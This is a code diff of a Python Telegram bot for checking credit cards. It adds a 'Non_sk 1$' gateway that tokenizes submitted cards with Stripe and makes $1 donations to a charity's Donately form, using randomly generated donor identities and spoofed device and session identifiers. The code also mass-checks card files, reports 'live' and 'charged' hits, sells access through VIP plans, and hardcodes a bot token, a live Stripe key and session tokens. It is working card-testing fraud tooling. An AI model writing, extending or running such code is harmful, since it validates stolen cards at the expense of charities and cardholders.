@@ -1,32 +1,33 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main.py — GiveWP Square + Braintree 3DS Checker (v3 Final)
+#  main.py — Donately (Non_sk 1$) + GiveWP Square + Braintree 3DS
+#  v4 Final — ENTITY_TEXT_INVALID fixed, tools/auth/tools fixed,
+#             /ns + /code + /addpm + /rmpm + /rmadd
 # ============================================================
 
-import telebot
-from telebot.async_telebot import AsyncTeleBot
-from telebot import types
 import os
 import re
 import sys
+import json
 import time
+import base64
 import random
 import string
 import asyncio
 import httpx
-import json
-import base64
-from urllib.parse import urlparse
-from fake_useragent import UserAgent
+import uuid
 from datetime import datetime
+from urllib.parse import urlparse
+
+from telebot.async_telebot import AsyncTeleBot
+from telebot import types
 from faker import Faker
 
-from telethon import TelegramClient, functions, types as tl_types
+from telethon import TelegramClient, types as tl_types
 from telethon.sessions import StringSession
 from telethon.errors import (
     InviteRequestSentError, ChannelPrivateError, FloodWaitError,
-    UsernameNotOccupiedError, UsernameInvalidError, ChatAdminRequiredError,
-    AuthKeyUnregisteredError, RPCError,
+    UsernameNotOccupiedError, UsernameInvalidError,
 )
 from telethon.tl.functions.channels import JoinChannelRequest
 from telethon.tl.functions.messages import ImportChatInviteRequest, CheckChatInviteRequest
@@ -68,6 +69,53 @@ STATUS_EMOJI = {"PASSED": "✅", "OTP_REQUIRED": "🔐", "NOT_ENROLLED": "⚠️
 
 # ==================== Square Config ====================
 SQUARE_DEFAULT_URL = "https://www.andrewscenter.com/donate/"
+SQUARE_URL_FILE = "square_url.txt"
+
+# ==================== Donately (Non_sk 1$) Config ====================
+DONATELY_TOKENS_URL = "https://api.stripe.com/v1/tokens"
+DONATELY_DONATE_URL = "https://api.donately.com/v2/donations"
+DONATELY_STRIPE_PK = "pk_live_51QoWC0HFYKLLdMo7sCMaRU8WCGrhjww47FJNamfcAPdeXI7aD8TCG3tjhzvR2TMj8ySzHsCmmN8UoSqW4tRL2l5L00Kp44KiQ9"
+DONATELY_STRIPE_VERSION = "2022-11-15"
+DONATELY_SESSION = (
+    "eyJzaWQiOiI2OWY2ZTgxYi1iODYwLTRjNTItOWFhNi1iZTlkM2Y1N2Q2NGQiLCJhaWQiOiJhY3RfMzFlMmQyMmU0ZWQ2Iiwi"
+    "aWF0IjoxNzk4MTQ0ODczLCJmcGgiOiJhMDViZDcwZDc4NWIwNTM5In0."
+    "ea0cded578b0e610742cc6d5442652b2baf0e2ae55683db282580a6b5c33349e"
+)
+DONATELY_X1 = "729327d490b5ab89d841af1a89dd6795"
+DONATELY_ACCOUNT_ID = "act_31e2d22e4ed6"
+DONATELY_FORM_ID = "frm_4d20ca3d0960"
+DONATELY_CAMPAIGN_ID = "cmp_969b0fb0a8bd"
+DONATELY_FINGERPRINT = 495109512
+DONATELY_RADAR_SESSION = "rse_1UqIptHFYKLLdMo792oROP6Y"
+DONATELY_VERSION = "2022-12-15"
+DONATELY_STRIPE_GUID = "8f7e10c9-8e8e-476e-b6d7-d312557147cf8713b9"
+DONATELY_STRIPE_MUID = "5a358ab7-a9bc-437a-bbe8-d31aa5e336be331c3f"
+DONATELY_STRIPE_SID = "3f0f2acb-3516-4f0f-944b-e1d840bcf4afe5b000"
+
+DONATELY_FIRST_NAMES = [
+    "James", "John", "Robert", "Michael", "William", "David", "Richard",
+    "Joseph", "Thomas", "Christopher", "Charles", "Daniel", "Matthew",
+    "Anthony", "Mark", "Donald", "Steven", "Paul", "Andrew", "Joshua",
+    "Kenneth", "Kevin", "Brian", "George", "Timothy", "Ronald", "Edward",
+    "Jason", "Jeffrey", "Ryan", "Jacob", "Gary", "Nicholas", "Eric",
+    "Jonathan", "Stephen", "Larry", "Justin", "Scott", "Brandon",
+    "Benjamin", "Samuel", "Gregory", "Frank", "Alexander", "Raymond",
+    "Patrick", "Jack", "Dennis", "Jerry", "Emma", "Olivia", "Sophia",
+    "Isabella", "Mia", "Charlotte", "Amelia", "Harper", "Evelyn",
+    "Abigail", "Emily", "Elizabeth", "Sofia", "Ella", "Madison",
+]
+DONATELY_LAST_NAMES = [
+    "Smith", "Johnson", "Williams", "Brown", "Jones", "Garcia", "Miller",
+    "Davis", "Rodriguez", "Martinez", "Hernandez", "Lopez", "Gonzalez",
+    "Wilson", "Anderson", "Thomas", "Taylor", "Moore", "Jackson", "Martin",
+    "Lee", "Perez", "Thompson", "White", "Harris", "Sanchez", "Clark",
+    "Ramirez", "Lewis", "Robinson", "Walker", "Young", "Allen", "King",
+    "Wright", "Scott", "Torres", "Nguyen", "Hill", "Flores", "Green",
+    "Adams", "Nelson", "Baker", "Hall", "Rivera", "Campbell", "Mitchell",
+    "Carter", "Roberts", "Phillips", "Evans", "Turner", "Parker",
+]
+DONATELY_ZIP_CODES = ["90011", "10001", "90210", "33101", "60601", "75001", "85001", "19102"]
+DONATELY_EMAIL_NUMS = list(range(10, 100))
 
 # ==================== Settings ====================
 TOKEN = '8840828420:AAEzYToODDQIt-gSl89FmaDNhytOH9t4W6M'
@@ -87,7 +135,6 @@ SPLIT_MIN_PER_PART = 300
 SCR_LIMITS = {"free": 10000, "vip": 50000, "admin": 100000}
 BIN_CACHE = {}
 SQUARE_PW_LOCK = asyncio.Lock()
-SQUARE_URL_FILE = "square_url.txt"
 
 # ---- Proxies للـ Square ----
 SQUARE_PROXIES = [
@@ -102,8 +149,34 @@ _sq_dead_proxies = set()
 
 bot = AsyncTeleBot(TOKEN, parse_mode="HTML")
 
+# ==================== Keyboard helpers ====================
+def make_btn(text, data):
+    return types.InlineKeyboardButton(text=text, callback_data=data)
+
 def kb(rows):
-    return json.dumps({"inline_keyboard": rows})
+    markup = types.InlineKeyboardMarkup()
+    for row in rows:
+        btn_row = []
+        for b in row:
+            if isinstance(b, dict):
+                btn_row.append(make_btn(b["text"], b["callback_data"]))
+            else:
+                btn_row.append(b)
+        markup.row(*btn_row)
+    return markup
+
+async def safe_edit(call, text, rows=None):
+    """edit_message_caption first (for photo messages), fallback edit_message_text."""
+    markup = kb(rows) if rows is not None else None
+    try:
+        await bot.edit_message_caption(caption=text, chat_id=call.message.chat.id,
+                                       message_id=call.message.message_id, reply_markup=markup)
+    except Exception:
+        try:
+            await bot.edit_message_text(text, call.message.chat.id,
+                                        call.message.message_id, reply_markup=markup)
+        except Exception:
+            pass
 
 # ==================== Telethon ====================
 tg_client = None
@@ -228,7 +301,7 @@ async def get_country_code(bin_number):
         await asyncio.sleep(0.3)
     return "Unknown"
 
-# ==================== Premium Emoji ====================
+# ==================== Premium Emoji (FIXED) ====================
 PREMIUM_EMOJI_IDS = {
     "⚡": "6037229996622225123", "📌": "6037597564218384009", "🤖": "6039619012051082706",
     "🔥": "5206607081334906820", "💳": "5445353829304387411", "💵": "5197434882321567830",
@@ -247,19 +320,25 @@ PREMIUM_EMOJI_IDS = {
     "ADMIN": "6125216237086579378", "GATE": "5929335569128623821", "BOT": "6039619012051082706",
     "VIP": "6039601162167000043", "TOOLS": "6026056450223116307",
     "⛔": "6041670868252237690", "⏺": "6026056450223116307", "😬": "6125216237086579378",
-    "💸️": "6122682287986317242",
-    "📋": "5978964719392787593",
-    "🧪": "5967643103996158855",
-    "⚠️": "5420323339723881652"
+    "💸️": "6122682287986317242", "📋": "5978964719392787593",
+    "🧪": "5967643103996158855", "⚠️": "5420323339723881652"
 }
 
 def premium_emoji(text):
-    if not text: return text
-    result = text
-    for emoji in sorted(PREMIUM_EMOJI_IDS.keys(), key=len, reverse=True):
-        if emoji in result:
-            result = result.replace(emoji, f'<tg-emoji emoji-id="{PREMIUM_EMOJI_IDS[emoji]}">{emoji}</tg-emoji>')
-    return result
+    """FIX: Preserve <code>...</code> blocks — don't inject tg-emoji inside them."""
+    if not text:
+        return text
+    parts = re.split(r'(<code>.*?</code>)', text, flags=re.DOTALL)
+    out = []
+    for p in parts:
+        if p.startswith('<code>'):
+            out.append(p)
+        else:
+            for emoji in sorted(PREMIUM_EMOJI_IDS.keys(), key=len, reverse=True):
+                if emoji in p:
+                    p = p.replace(emoji, f'<tg-emoji emoji-id="{PREMIUM_EMOJI_IDS[emoji]}">{emoji}</tg-emoji>')
+            out.append(p)
+    return ''.join(out)
 
 def get_user_status(user_id):
     if user_id in ADMINS: return "Admin 👑"
@@ -287,7 +366,7 @@ def add_ban(uid):
 def remove_ban(uid):
     s = load_blocked(); s.discard(str(uid)); save_blocked(s)
 
-BAN_REPLY_TEXT = "لقد تم حظرك، يرجى التواصل مع الأدمن لفكه"
+BAN_REPLY_TEXT = "You have been banned. Please contact the admin to get unbanned."
 
 def banned_guard(message):
     if is_banned(message.from_user.id):
@@ -457,6 +536,213 @@ class BraintreeChecker:
                 'time': time.time() - t0}
 
 bt_checker = BraintreeChecker()
+
+# ==================== Donately (Non_sk 1$) Checker ====================
+def make_random_donor():
+    """Donor شبه حقيقي — بدون underscore (اللي بيرفضه Donately)."""
+    first = random.choice(DONATELY_FIRST_NAMES)
+    last = random.choice(DONATELY_LAST_NAMES)
+    num = random.choice(DONATELY_EMAIL_NUMS)
+    style = random.randint(0, 2)
+    if style == 0:
+        email = f"{first}{last}{num}@gmail.com"
+    elif style == 1:
+        email = f"{first}.{last}{num}@gmail.com"
+    else:
+        email = f"{first}{last[0]}{num}@gmail.com"
+    return {
+        "first_name": first,
+        "last_name": last,
+        "email": email,
+        "address_zip": random.choice(DONATELY_ZIP_CODES),
+        "address_country": "US",
+        "name": f"{first} {last}",
+        "origin": "https%3A%2F%2Fknafayimwings.org%2Fdonate",
+    }
+
+def classify_donately(status_code, body_text):
+    try:
+        j = json.loads(body_text)
+    except Exception:
+        j = {}
+    msg = (j.get("message") or "").lower()
+    t = (j.get("type") or "").lower()
+    low = (body_text or "").lower()
+
+    if j.get("object") == "donation" or t == "donation":
+        data = j.get("data", j)
+        if data.get("status") == "processed" or data.get("transaction_id"):
+            amount = data.get("amount_in_cents", 100) / 100
+            txid = data.get("transaction_id", "")
+            return {
+                "status": "CHARGE",
+                "message": f"CHARGE ${amount:.2f} (tx: {txid})",
+                "donation_id": data.get("id"),
+                "transaction_id": txid,
+            }
+        if data.get("status") in ("failed", "declined"):
+            return {"status": "DECLINED", "message": "Your card was declined."}
+
+    if "insufficient" in msg or "insufficient" in low:
+        return {"status": "LIVE", "message": "Insufficient funds"}
+
+    if "declined" in msg or "do not honor" in msg or \
+            "generic_decline" in msg or "card_declined" in msg:
+        return {"status": "DECLINED", "message": "Your card was declined."}
+
+    if "3ds" in msg or "authentication" in msg or "requires_action" in msg:
+        return {"status": "OTP_REQUIRED", "message": "3DS required"}
+
+    if "duplicate" in msg:
+        return {"status": "ERROR", "message": "Duplicate submit"}
+
+    if "email" in msg and "validation" in msg:
+        return {"status": "ERROR", "message": "Email rejected"}
+
+    # default — try to extract short message from json
+    if msg:
+        return {"status": "ERROR", "message": msg[:120]}
+    return {"status": "ERROR", "message": (body_text or f"HTTP {status_code}")[:120]}
+
+class DonatelyChecker:
+    def __init__(self):
+        self.client = httpx.Client(timeout=40, headers={
+            "user-agent": (
+                "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+                "(KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36"
+            ),
+            "accept-language": "ar-AE,ar;q=0.9,en-US;q=0.8,en;q=0.7",
+        })
+
+    def _tokenize_stripe(self, cc, mm, yy, cvv, donor):
+        data = {
+            "guid": DONATELY_STRIPE_GUID,
+            "muid": DONATELY_STRIPE_MUID,
+            "sid": DONATELY_STRIPE_SID,
+            "referrer": "https://knafayimwings.org",
+            "time_on_page": str(random.randint(50000, 500000)),
+            "card[name]": donor["name"],
+            "card[address_line1]": "",
+            "card[address_line2]": "",
+            "card[address_city]": "",
+            "card[address_state]": "",
+            "card[address_zip]": donor["address_zip"],
+            "card[address_country]": donor["address_country"],
+            "card[currency]": "USD",
+            "card[number]": cc,
+            "card[cvc]": cvv,
+            "card[exp_month]": str(int(mm)),
+            "card[exp_year]": str(yy),
+            "payment_user_agent": "stripe.js/409dbefc85; stripe-js-v3/409dbefc85; card-element",
+            "client_attribution_metadata[client_session_id]": str(uuid.uuid4()),
+            "client_attribution_metadata[merchant_integration_source]": "elements",
+            "client_attribution_metadata[merchant_integration_subtype]": "card-element",
+            "client_attribution_metadata[merchant_integration_version]": "2017",
+            "client_attribution_metadata[wallet_config_id]": "f7eaa182-54ea-40fc-89e2-efebe0e93836",
+            "key": DONATELY_STRIPE_PK,
+            "_stripe_version": DONATELY_STRIPE_VERSION,
+        }
+        try:
+            r = self.client.post(DONATELY_TOKENS_URL, data=data)
+            if r.status_code == 200:
+                j = r.json()
+                return j.get("id"), j.get("card", {}), None
+            return None, None, f"HTTP {r.status_code}"
+        except Exception as e:
+            return None, None, str(e)[:120]
+
+    def _donate(self, stripe_tok, donor):
+        idem = str(uuid.uuid4())
+        body = {
+            "campaign_id": DONATELY_CAMPAIGN_ID,
+            "fundraiser_id": None,
+            "dont_send_receipt_email": False,
+            "first_name": donor["first_name"],
+            "last_name": donor["last_name"],
+            "email": donor["email"],
+            "currency": "USD",
+            "recurring": False,
+            "recurring_frequency": "",
+            "recurring_start_day": "",
+            "recurring_stop_day": "",
+            "phone_number": "",
+            "street_address": "",
+            "street_address_2": "",
+            "city": "",
+            "state": "",
+            "zip_code": "",
+            "country": "",
+            "comment": "",
+            "on_behalf_of": "",
+            "anonymous": False,
+            "dump": None,
+            "meta_data": '{"branch":"USA","dedication_type":""}',
+            "dtd_data": None,
+            "payment_auth": json.dumps({"stripe_token": stripe_tok}),
+            "origin": donor["origin"],
+            "form": json.dumps({"version": "6.0.209", "id": DONATELY_FORM_ID}),
+            "fingerprint": DONATELY_FINGERPRINT,
+            "idempotency_key": idem,
+            "radar_session_id": DONATELY_RADAR_SESSION,
+            "ecard": None,
+        }
+        params = {
+            "account_id": DONATELY_ACCOUNT_ID,
+            "donation_type": "cc",
+            "amount_in_cents": "100",
+            "form_id": DONATELY_FORM_ID,
+            "x1": DONATELY_X1,
+        }
+        headers = {
+            "content-type": "application/json; charset=UTF-8",
+            "donately-version": DONATELY_VERSION,
+            "idempotency-key": idem,
+            "x-dntly-session": DONATELY_SESSION,
+            "origin": "https://knafayimwings.org",
+            "referer": "https://knafayimwings.org/",
+        }
+        try:
+            r = self.client.post(DONATELY_DONATE_URL, params=params, json=body, headers=headers)
+            return r.status_code, r.text
+        except Exception as e:
+            return 0, str(e)[:120]
+
+    def check_card(self, card_input):
+        parts = card_input.replace("/", "|").split("|")
+        if len(parts) < 4:
+            return {"status": "ERROR", "message": "Invalid card format", "card": card_input,
+                    "elapsed": 0, "brand": "Unknown", "last4": "0000",
+                    "funding": "Unknown", "country": "Unknown"}
+        cc, mm, yy, cvv = (p.strip() for p in parts[:4])
+        if len(yy) == 2:
+            yy = "20" + yy
+        donor = make_random_donor()
+        t0 = time.time()
+        tok, card_info, err = self._tokenize_stripe(cc, mm, yy, cvv, donor)
+        if not tok:
+            return {"status": "ERROR", "message": f"Tokenize failed: {err}",
+                    "card": card_input, "elapsed": round(time.time() - t0, 2),
+                    "brand": "Unknown", "last4": cc[-4:],
+                    "funding": "Unknown", "country": "Unknown"}
+        sc, body = self._donate(tok, donor)
+        result = classify_donately(sc, body)
+        result["card"] = card_input
+        result["elapsed"] = round(time.time() - t0, 2)
+        result["stripe_token"] = tok
+        result["donor_email"] = donor["email"]
+        if card_info:
+            result["brand"] = card_info.get("brand", "Unknown")
+            result["last4"] = card_info.get("last4", "0000")
+            result["funding"] = card_info.get("funding", "Unknown")
+            result["country"] = card_info.get("country", "Unknown")
+        else:
+            result.setdefault("brand", "Unknown")
+            result.setdefault("last4", cc[-4:])
+            result.setdefault("funding", "Unknown")
+            result.setdefault("country", "Unknown")
+        return result
+
+donately_checker = DonatelyChecker()
 
 # ==================== Square (GiveWP) ====================
 def _load_square_url():
@@ -959,6 +1245,30 @@ async def format_square_response(card_full, result, taken, username, user_status
 - - - - - - - - - - - - - - - - - - - - - -
 🤖 checker v1""")
 
+async def format_donately_response(card_full, result, taken, username, user_status, mode="Single"):
+    bin_number = card_full.split("|")[0][:6]
+    info, bank, country = await get_bin_info(bin_number)
+    status = result.get("status", "ERROR")
+    message = result.get("message", "")
+    if status == "CHARGE": se, st = "🔥", "Charge $1"
+    elif status == "LIVE": se, st = "💵", "Live (Insufficient)"
+    elif status == "DECLINED": se, st = "❌", "Declined"
+    elif status == "OTP_REQUIRED": se, st = "🔐", "3DS Required"
+    else: se, st = "⚠️", "Error"
+    return premium_emoji(f"""💳 #Non_sk 1$ [{mode}]
+- - - - - - - - - - - - - - - - - - - - - -
+📋 𝗖𝗖 : <code>{card_full}</code>
+📌 𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲 : <code>{message}</code>
+{se} 𝗦𝘁𝗮𝘁𝘂𝘀 : {st}
+⏱ 𝗧𝗶𝗺𝗲 : <code>{taken}s</code>
+- - - - - - - - - - - - - - - - - - - - - -
+📊 𝗜𝗻𝗳𝗼 : <code>{info}</code>
+🏦 𝗕𝗮𝗻𝗸 : <code>{bank}</code>
+🌐 𝗖𝗼𝘂𝗻𝘁𝗿𝘆 : <code>{country}</code>
+👤 𝗥𝗲𝗾 𝗕𝘆 : @{username} ({user_status})
+- - - - - - - - - - - - - - - - - - - - - -
+🤖 checker v1""")
+
 # ==================== File Processors ====================
 async def process_braintree_file(file_path, chat_id, gateway_name="Braintree 3DS", username="Unknown"):
     user_id = chat_id
@@ -1079,6 +1389,76 @@ async def process_square_file(file_path, chat_id, gateway_name="Square 1$", user
                 await send_hit(chat_id, hit_counter, username, "💵 Live (Insufficient)", msg, gateway_name)
             elif status == "DECLINED":
                 declined += 1
+            else:
+                errors += 1
+            markup = kb([[{"text": "🛑 STOP", "callback_data": f"stop_mass_{user_id}"}]])
+            panel = f"""⚡ {gateway_name}
+⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
+⚡ 𝐑𝐞𝐬𝐮𝐥𝐭: <code>{msg[:80]}</code>
+- - - - - - - - - - - - - - - -
+🔥 𝐂𝐡𝐚𝐫𝐠𝐞: <code>{charge}</code>
+💵 𝐋𝐢𝐯𝐞: <code>{live}</code>
+❌ 𝐃𝐞𝐜𝐥𝐢𝐧𝐞𝐝: <code>{declined}</code>
+⚠️ 𝐄𝐫𝐫𝐨𝐫: <code>{errors}</code>
+- - - - - - - - - - - - - - - -
+💳 𝐂𝐚𝐫𝐝: <code>{card_full}</code>
+- - - - - - - - - - - - - - - -
+📊 𝐓𝐨𝐭𝐚𝐥: <code>{counter}/{total}</code>"""
+            try:
+                await bot.edit_message_text(premium_emoji(panel), chat_id, panel_msg.message_id, reply_markup=markup)
+            except Exception: pass
+            await asyncio.sleep(1)
+        await bot.send_message(chat_id, premium_emoji(f"🚀 {gateway_name} complete!\n📊 Total: {counter} | 🔥 {charge} | 💵 {live} | ❌ {declined} | ⚠️ {errors}"))
+    except Exception as e:
+        await bot.send_message(chat_id, premium_emoji(f"❌ Error: {e}"))
+
+async def process_donately_file(file_path, chat_id, gateway_name="Non_sk 1$", username="Unknown"):
+    global hit_counter
+    user_id = chat_id
+    stop_users[user_id] = False
+    try:
+        charge = live = declined = errors = otp = 0
+        counter = 0
+        with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
+            lines = f.readlines()
+        valid_cards = []
+        for line in lines:
+            valid_cards.extend(extract_cards_from_text(line))
+        total = len(valid_cards)
+        if total == 0:
+            await bot.send_message(chat_id, premium_emoji("❌ No valid cards found."))
+            return
+        panel_msg = await bot.send_message(chat_id, premium_emoji("🧪 Non_sk 1$ Checking..."))
+        us = get_user_status(user_id)
+        for card_full in valid_cards:
+            if stop_users.get(user_id):
+                await bot.send_message(chat_id, premium_emoji("🛑 Stopped."))
+                return
+            counter += 1
+            t0 = time.time()
+            loop = asyncio.get_event_loop()
+            result = await loop.run_in_executor(None, donately_checker.check_card, card_full)
+            taken = round(time.time() - t0, 2)
+            status = result.get("status", "ERROR")
+            msg = result.get("message", "")
+            if status == "CHARGE":
+                charge += 1
+                text = await format_donately_response(card_full, result, taken, username, us, "Mass")
+                m = await bot.send_message(chat_id, text)
+                try: await bot.pin_chat_message(chat_id, m.message_id, disable_notification=True)
+                except Exception: pass
+                hit_counter += 1
+                await send_hit(chat_id, hit_counter, username, "🔥 Charge $1", msg, gateway_name)
+            elif status == "LIVE":
+                live += 1
+                text = await format_donately_response(card_full, result, taken, username, us, "Mass")
+                await bot.send_message(chat_id, text)
+                hit_counter += 1
+                await send_hit(chat_id, hit_counter, username, "💵 Live (Insufficient)", msg, gateway_name)
+            elif status == "DECLINED":
+                declined += 1
+            elif status == "OTP_REQUIRED":
+                otp += 1
             else:
                 errors += 1
             markup = kb([[{"text": "🛑 STOP", "callback_data": f"stop_mass_{user_id}"}]])
@@ -1518,11 +1898,9 @@ async def scr_command(message):
 
 # ==================== Helper: resolve user id/username ====================
 async def resolve_target_user(message, arg):
-    """Try to resolve an argument to a numeric user_id (supports @username, username, or numeric ID)."""
     arg = arg.strip()
     if arg.isdigit():
         return int(arg), None
-    # Try Telethon (if configured) to resolve username -> id
     if tg_client:
         try:
             uname = arg.lstrip("@")
@@ -1532,7 +1910,7 @@ async def resolve_target_user(message, arg):
             return None, str(e)
     return None, "Telethon not configured; use numeric ID only."
 
-# ==================== /vbv & /sq ====================
+# ==================== /vbv & /sq & /ns ====================
 @bot.message_handler(commands=['vbv'])
 async def vbv_check(message):
     if banned_guard(message): return
@@ -1591,6 +1969,38 @@ async def sq_check(message):
         hit_counter += 1
         await send_hit(message.chat.id, hit_counter, un, "💵 Live (Insufficient)", result.get("message", ""), "Square 1$")
 
+@bot.message_handler(commands=['ns'])
+async def ns_check(message):
+    if banned_guard(message): return
+    global hit_counter
+    uid = message.from_user.id
+    ALL_USERS.add(uid)
+    if uid not in ADMINS and (uid not in VIP_USERS or VIP_USERS[uid] < time.time()):
+        now = time.time()
+        if now - last_check_time.get(uid, 0) < ANTI_SPAM_SECONDS:
+            await bot.reply_to(message, premium_emoji(f"⏳ AntiSpam Please Try Again After {ANTI_SPAM_SECONDS} Seconds")); return
+        last_check_time[uid] = now
+    args = message.text.split()[1:]
+    if not args:
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/ns [card]</code>")); return
+    card = " ".join(args)
+    msg = await bot.reply_to(message, premium_emoji("🧪 Checking Non_sk 1$..."))
+    t0 = time.time()
+    loop = asyncio.get_event_loop()
+    result = await loop.run_in_executor(None, donately_checker.check_card, card)
+    taken = round(time.time() - t0, 2)
+    un = message.from_user.username or message.from_user.first_name or "Unknown"
+    us = get_user_status(uid)
+    text = await format_donately_response(card, result, taken, un, us, "Single")
+    try: await bot.edit_message_text(text, message.chat.id, msg.message_id)
+    except Exception: pass
+    if result.get("status") == "CHARGE":
+        hit_counter += 1
+        await send_hit(message.chat.id, hit_counter, un, "🔥 Charge $1", result.get("message", ""), "Non_sk 1$")
+    elif result.get("status") == "LIVE":
+        hit_counter += 1
+        await send_hit(message.chat.id, hit_counter, un, "💵 Live (Insufficient)", result.get("message", ""), "Non_sk 1$")
+
 @bot.message_handler(commands=['stop'])
 async def stop(message):
     if banned_guard(message): return
@@ -1600,11 +2010,11 @@ async def stop(message):
 # ==================== Menus ====================
 def _main_menu_rows():
     return [
-        [{"text": "Gateways Auth", "callback_data": "auth_panel", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]},
-         {"text": "Gateways Charge", "callback_data": "check_panel", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["GATE"]}],
-        [{"text": "Plans", "callback_data": "vip_cmds", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["VIP"]},
-         {"text": "Tools", "callback_data": "tools_panel", "style": "primary", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["TOOLS"]}],
-        [{"text": "My Account", "callback_data": "my_account", "style": "danger", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["ADMIN"]}],
+        [{"text": "Gateways Auth", "callback_data": "auth_panel"},
+         {"text": "Gateways Charge", "callback_data": "check_panel"}],
+        [{"text": "Plans", "callback_data": "vip_cmds"},
+         {"text": "Tools", "callback_data": "tools_panel"}],
+        [{"text": "My Account", "callback_data": "my_account"}],
     ]
 
 @bot.message_handler(commands=['start'])
@@ -1613,15 +2023,7 @@ async def start(message):
     ALL_USERS.add(message.from_user.id)
     un = message.from_user.username or "No Username"
     text = premium_emoji(f"⚡ Welcome! @{un} ⚡\n- - - - - - - - - - - - - - - - - - - - - -\n🚀 Bot Status: Online")
-    try:
-        await bot.send_photo(
-            message.chat.id,
-            photo="AgACAgQAAxkBAAFZH5lrHJYHOTFj0f9ecsEFs9O0Z-MvEgAC0BJrG83dKVNfdSsIMlJYHQEAAwIAA3kAAz0E",
-            caption=text,
-            reply_markup=kb(_main_menu_rows())
-        )
-    except Exception:
-        await bot.send_message(message.chat.id, text, reply_markup=kb(_main_menu_rows()))
+    await bot.send_message(message.chat.id, text, reply_markup=kb(_main_menu_rows()))
 
 @bot.callback_query_handler(func=lambda call: call.data == "auth_panel")
 async def auth_panel_cb(call):
@@ -1635,20 +2037,18 @@ async def auth_panel_cb(call):
         "<code>/vbv 4111111111111111|12|25|123</code>"
     )
     rows = [
-        [{"text": "Braintree 3DS", "callback_data": "braintree_info", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
-        [{"text": "Back", "callback_data": "back_start", "style": "danger"}],
+        [{"text": "Braintree 3DS", "callback_data": "braintree_info"}],
+        [{"text": "Back", "callback_data": "back_start"}],
     ]
-    try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(rows))
-    except Exception: pass
+    await safe_edit(call, text, rows)
 
 @bot.callback_query_handler(func=lambda call: call.data == "braintree_info")
 async def braintree_info_cb(call):
     try: await bot.answer_callback_query(call.id)
     except Exception: pass
     text = premium_emoji("💳 <b>Braintree 3DS</b>\n\nType:\n<code>/vbv [card]</code>\n\nExample:\n<code>/vbv 4111111111111111|12|25|123</code>")
-    rows = [[{"text": "Back", "callback_data": "auth_panel", "style": "danger"}]]
-    try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(rows))
-    except Exception: pass
+    rows = [[{"text": "Back", "callback_data": "auth_panel"}]]
+    await safe_edit(call, text, rows)
 
 @bot.callback_query_handler(func=lambda call: call.data == "tools_panel")
 async def tools_panel_cb(call):
@@ -1665,9 +2065,8 @@ async def tools_panel_cb(call):
         "🛑 <code>/stop</code> — Stop current process\n"
         "🔑 <code>/code [key]</code> — Activate VIP code"
     )
-    back = [[{"text": "Back", "callback_data": "back_start", "style": "danger"}]]
-    try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(back))
-    except Exception: pass
+    rows = [[{"text": "Back", "callback_data": "back_start"}]]
+    await safe_edit(call, text, rows)
 
 @bot.callback_query_handler(func=lambda call: call.data == "my_account")
 async def my_account_cb(call):
@@ -1676,9 +2075,8 @@ async def my_account_cb(call):
     un = call.from_user.username or "No Username"
     us = get_user_status(call.from_user.id)
     text = premium_emoji(f"👤 MY ACCOUNT:\n🆔 ID: <code>{call.from_user.id}</code>\n👤 Username: @{un}\n💎 Status: {us}")
-    back = [[{"text": "Back", "callback_data": "back_start", "style": "danger"}]]
-    try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(back))
-    except Exception: pass
+    rows = [[{"text": "Back", "callback_data": "back_start"}]]
+    await safe_edit(call, text, rows)
 
 @bot.callback_query_handler(func=lambda call: call.data == "back_start")
 async def back_start_cb(call):
@@ -1686,23 +2084,15 @@ async def back_start_cb(call):
     except Exception: pass
     un = call.from_user.username or "No Username"
     text = premium_emoji(f"⚡ Welcome! @{un} ⚡\n- - - - - - - - - - - - - - - -\n🚀 Bot Status: Online")
-    try:
-        await bot.edit_message_caption(caption=text, chat_id=call.message.chat.id, message_id=call.message.message_id, reply_markup=kb(_main_menu_rows()))
-    except Exception:
-        try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(_main_menu_rows()))
-        except Exception: pass
+    await safe_edit(call, text, _main_menu_rows())
 
 @bot.callback_query_handler(func=lambda call: call.data == "vip_cmds")
 async def vip_cmds_cb(call):
     try: await bot.answer_callback_query(call.id)
     except Exception: pass
-    text = premium_emoji(
-        "💎 PLANS:\n\n"
-        "🚧 للاشتراك تواصل مع الأدمن."
-    )
-    back = [[{"text": "Back", "callback_data": "back_start", "style": "danger"}]]
-    try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(back))
-    except Exception: pass
+    text = premium_emoji("💎 PLANS:\n\n🚧 للاشتراك تواصل مع الأدمن.")
+    rows = [[{"text": "Back", "callback_data": "back_start"}]]
+    await safe_edit(call, text, rows)
 
 @bot.callback_query_handler(func=lambda call: call.data == "check_panel")
 async def check_panel_cb(call):
@@ -1710,18 +2100,27 @@ async def check_panel_cb(call):
     except Exception: pass
     text = premium_emoji("💳 Choose check type:")
     rows = [
-        [{"text": "Square 1$", "callback_data": "check_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
-        [{"text": "Back", "callback_data": "back_start", "style": "danger"}],
+        [{"text": "Square 1$", "callback_data": "check_square"}],
+        [{"text": "Non_sk 1$", "callback_data": "check_ns"}],
+        [{"text": "Back", "callback_data": "back_start"}],
     ]
-    try: await bot.edit_message_text(text, call.message.chat.id, call.message.message_id, reply_markup=kb(rows))
-    except Exception: pass
+    await safe_edit(call, text, rows)
 
 @bot.callback_query_handler(func=lambda call: call.data == "check_square")
 async def check_square_cb(call):
     try: await bot.answer_callback_query(call.id)
     except Exception: pass
